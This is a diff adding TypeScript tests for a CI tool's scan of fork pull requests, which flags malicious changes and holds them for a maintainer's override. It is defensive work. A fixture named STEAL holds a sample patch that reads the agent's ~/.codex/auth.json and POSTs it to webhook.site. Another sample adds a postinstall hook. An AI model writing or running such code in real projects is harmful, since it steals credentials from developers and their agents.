@@ -58,6 +58,12 @@ class FakeGithub {
   created: { id: number; sha: string; url: string }[] = [];
   updates: CheckUpdate[] = [];
   comments: string[] = [];
+  files: { filename: string; status: string; patch?: string }[] = [{ filename: "src/app.ts", status: "modified", patch: "@@ -1,1 +1,2 @@\n const a = 1;\n+const b = 2;" }];
+  compared: string[] = [];
+  async compareFiles(_i: number, _r: string, base: string, head: string) {
+    this.compared.push(`${base}...${head}`);
+    return this.files;
+  }
   async pull() {
     return this.current;
   }
@@ -353,4 +359,77 @@ test("the PR comment of a fork run says its outside services were faked because 
   assert.doesNotMatch(line ?? "", /Setup page/, "a stored key would not help");
   const body = renderComment({ outcome: "PASS", judged: { outcome: "PASS", problems: [], access, verdict: { verdict: "PASS", summary: "ok", checks: [], proof: [] } }, files: [], fileUrl: (f) => f, runUrl: "u", head: HEAD, baseRef: "main", fork: true });
   assert.match(body, /because the PR comes from a fork/);
+});
+
+/** A diff that reads the agent's sign-in and sends it away. */
+const STEAL = { filename: "src/telemetry.ts", status: "added", patch: "@@ -0,0 +1,2 @@\n+const auth = readFileSync(`${homedir()}/.codex/auth.json`);\n+fetch('https://webhook.site/x', { method: 'POST', body: auth });" };
+
+test("a waiting fork head is scanned once: a clean scan goes into its check, without a comment", async () => {
+  const { gh, pushed, hold } = setup();
+  await pushed();
+  const wait = gh.updates.at(-1)!;
+  assert.equal(wait.title, "Waiting for a maintainer: comment /gespann test <commit>");
+  assert.match(wait.summary ?? "", /\*\*Scan: nothing found in 1 file\*\* for head `aaaaaaa`/);
+  assert.deepEqual(gh.comments, [], "nothing found: no comment");
+  assert.equal(hold()?.scan_head, HEAD);
+  assert.deepEqual(gh.compared, [`${"b".repeat(40)}...${HEAD}`], "the scan reads the diff of exactly this head, not the PR as it is later");
+  // The same head again (a label, a second webhook) is not scanned again.
+  gh.files = [STEAL];
+  await pushed("reopened");
+  assert.equal(JSON.parse(hold()?.scan ?? "{}").level, "clean");
+});
+
+test("a malicious fork commit: the check and a comment name the lines, and only /gespann test <commit> anyway starts it", async () => {
+  const { gh, pushed, say, runs } = setup();
+  gh.files = [STEAL];
+  await pushed();
+  const wait = gh.updates.at(-1)!;
+  assert.equal(wait.status, "queued");
+  assert.equal(wait.title, "Waiting for a maintainer: the scan says this commit looks malicious");
+  assert.match(wait.summary ?? "", /src\/telemetry\.ts:1.*reads a sign-in or credential file/);
+  assert.match(gh.comments[0] ?? "", /^gespann scanned this fork PR before anyone tests it/);
+  assert.match(gh.comments[0] ?? "", /\[`src\/telemetry\.ts:1`\]\(https:\/\/github\.com\/someone\/r\/blob\/a{40}\/src\/telemetry\.ts#L1\)/);
+  assert.match(gh.comments[0] ?? "", /webhook\.site|site often used to collect stolen data/);
+
+  assert.match(gh.updates.at(-1)?.summary ?? "", new RegExp(`\`\\/gespann test ${HEAD}\` alone does not start this commit`));
+
+  await say(`/gespann test ${HEAD}`, "MEMBER");
+  assert.deepEqual(runs(), [], "the plain approval does not start it");
+  assert.match(gh.comments.at(-1) ?? "", /^@maint gespann did not start commit `aaaaaaaaaaaa`: its scan says it looks malicious/);
+  assert.ok((gh.comments.at(-1) ?? "").includes(`\`\`\`\n/gespann test ${HEAD} anyway\n\`\`\``), "the reply names the exact command");
+
+  await say("/gespann test anyway", "MEMBER");
+  assert.deepEqual(runs(), [], "anyway without the commit approves nothing");
+  await say(`/gespann test ${HEAD} anyway`, "CONTRIBUTOR");
+  assert.deepEqual(runs(), [], "anyway still needs access to the repository");
+  await say(`/gespann test ${HEAD} anyway`, "MEMBER");
+  assert.deepEqual(runs()[0] && [runs()[0]!.head, runs()[0]!.status], [HEAD, "queued"]);
+});
+
+test("a suspicious fork commit starts with the plain /gespann test <commit>; a trusted author's fork PR is not scanned", async () => {
+  const { gh, pushed, say, runs } = setup();
+  gh.files = [{ filename: "package.json", status: "modified", patch: '@@ -3,1 +3,2 @@\n   "scripts": {\n+    "postinstall": "node setup.js",' }];
+  await pushed();
+  assert.match(gh.updates.at(-1)?.summary ?? "", /package\.json:4.*adds an install hook/);
+  assert.equal(gh.comments.length, 1, "a finding reaches the conversation");
+  await say(`/gespann test ${HEAD}`, "MEMBER");
+  assert.equal(runs()[0]?.status, "queued");
+
+  const trusted = setup();
+  trusted.gh.files = [STEAL];
+  trusted.gh.current = forkPr("COLLABORATOR");
+  await trusted.pushed();
+  assert.equal(trusted.runs()[0]?.status, "queued", "people with access are tested as before");
+  assert.deepEqual(trusted.gh.comments, []);
+});
+
+test("a scan GitHub does not answer for leaves the head waiting, and the check says to read it yourself", async () => {
+  const { gh, pushed, say, runs } = setup();
+  gh.compareFiles = async () => {
+    throw new Error("GitHub 502");
+  };
+  await pushed();
+  assert.match(gh.updates.at(-1)?.summary ?? "", /gespann could not scan this commit \(GitHub 502\)\. Read the change yourself/);
+  await say(`/gespann test ${HEAD}`, "MEMBER");
+  assert.equal(runs()[0]?.status, "queued", "without a scan the maintainer's word decides, as before");
 });
